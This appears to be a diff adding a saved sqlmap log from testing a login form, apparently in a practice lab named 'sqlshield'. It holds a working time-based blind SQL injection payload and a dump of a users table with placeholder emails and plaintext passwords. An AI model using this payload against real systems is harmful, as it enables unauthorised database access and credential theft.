@@ -1,0 +1,103 @@
+sqlmap identified the following injection point(s) with a total of 748 HTTP(s) requests:
+---
+Parameter: username (POST)
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: username=admin' AND (SELECT 1615 FROM (SELECT(SLEEP(5)))wgyJ)-- AtJo&password=123&login=Login
+---
+web server operating system: Linux Debian
+web application technology: PHP, PHP 8.2.36, Apache 2.4.71
+back-end DBMS: MySQL >= 5.0.12
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: username (POST)
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: username=admin' AND (SELECT 1615 FROM (SELECT(SLEEP(5)))wgyJ)-- AtJo&password=123&login=Login
+---
+web server operating system: Linux Debian
+web application technology: PHP 8.2.36, Apache 2.4.71, PHP
+back-end DBMS: MySQL >= 5.0.12
+available databases [3]:
+[*] information_schema
+[*] performance_schema
+[*] sqlshield
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: username (POST)
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: username=admin' AND (SELECT 1615 FROM (SELECT(SLEEP(5)))wgyJ)-- AtJo&password=123&login=Login
+---
+web server operating system: Linux Debian
+web application technology: Apache 2.4.71, PHP 8.2.36, PHP
+back-end DBMS: MySQL >= 5.0.12
+Database: sqlshield
+[1 table]
++-------+
+| users |
++-------+
+
+Database: sqlshield
+Table: users
+[31 entries]
++----+--------------------+----------+----------+
+| id | email              | password | username |
++----+--------------------+----------+----------+
+| 1  | admin@example.com  | admin123 | admin    |
+| 2  | user01@example.com | pass01   | user01   |
+| 3  | user02@example.com | pass02   | user02   |
+| 4  | user03@example.com | pass03   | user03   |
+| 5  | user04@example.com | pass04   | user04   |
+| 6  | user05@example.com | pass05   | user05   |
+| 7  | user06@example.com | pass06   | user06   |
+| 8  | user07@example.com | pass07   | user07   |
+| 9  | user08@example.com | pass08   | user08   |
+| 10 | user09@example.com | pass09   | user09   |
+| 11 | user10@example.com | pass10   | user10   |
+| 12 | user11@example.com | pass11   | user11   |
+| 13 | user12@example.com | pass12   | user12   |
+| 14 | user13@example.com | pass13   | user13   |
+| 15 | user14@example.com | pass14   | user14   |
+| 16 | user15@example.com | pass15   | user15   |
+| 17 | user16@example.com | pass16   | user16   |
+| 18 | user17@example.com | pass17   | user17   |
+| 19 | user18@example.com | pass18   | user18   |
+| 20 | user19@example.com | pass19   | user19   |
+| 21 | user20@example.com | pass20   | user20   |
+| 22 | user21@example.com | pass21   | user21   |
+| 23 | user22@example.com | pass22   | user22   |
+| 24 | user23@example.com | pass23   | user23   |
+| 25 | user24@example.com | pass24   | user24   |
+| 26 | user25@example.com | pass25   | user25   |
+| 27 | user26@example.com | pass26   | user26   |
+| 28 | user27@example.com | pass27   | user27   |
+| 29 | user28@example.com | pass28   | user28   |
+| 30 | user29@example.com | pass29   | user29   |
+| 31 | user30@example.com | pass30   | user30   |
++----+--------------------+----------+----------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: username (POST)
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: username=admin' AND (SELECT 1615 FROM (SELECT(SLEEP(5)))wgyJ)-- AtJo&password=123&login=Login
+---
+web server operating system: Linux Debian
+web application technology: PHP, PHP 8.2.36, Apache 2.4.71
+back-end DBMS: MySQL >= 5.0.12
+Database: sqlshield
+Table: users
+[5 entries]
++----+--------------------+----------+----------+
+| id | email              | password | username |
++----+--------------------+----------+----------+
+| 1  | admin@example.com  | admin123 | admin    |
+| 2  | user01@example.com | pass01   | user01   |
+| 3  | user02@example.com | pass02   | user02   |
+| 4  | user03@example.com | pass03   | user03   |
+| 5  | user04@example.com | pass04   | user04   |
++----+--------------------+----------+----------+
+
